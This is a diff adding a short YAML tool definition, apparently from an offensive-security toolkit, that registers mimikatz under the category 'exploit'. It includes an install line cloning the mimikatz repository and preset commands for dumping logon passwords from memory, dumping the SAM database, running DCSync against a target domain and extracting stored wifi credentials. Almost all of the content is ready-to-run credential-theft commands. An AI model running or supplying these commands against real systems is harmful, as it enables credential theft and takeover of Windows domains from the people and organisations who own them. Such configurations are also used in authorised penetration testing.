@@ -1,0 +1,16 @@
+name: mimikatz
+description: Windows credential extraction and pass-the-hash
+author: gentilkiwi
+category: exploit
+tools:
+- mimikatz.exe
+install:
+  git: git clone https://github.com/gentilkiwi/mimikatz.git /opt/mimikatz
+default_cmd: wine /opt/mimikatz/x64/mimikatz.exe privilege::debug sekurlsa::logonpasswords
+  exit
+commands:
+  lsa: wine /opt/mimikatz/x64/mimikatz.exe privilege::debug sekurlsa::logonpasswords
+    exit
+  sam: wine /opt/mimikatz/x64/mimikatz.exe privilege::debug lsadump::sam exit
+  dc: wine /opt/mimikatz/x64/mimikatz.exe lsadump::dcsync /domain:{target} exit
+  wifi: wine /opt/mimikatz/x64/mimikatz.exe privilege::debug sekurlsa::wifi exit
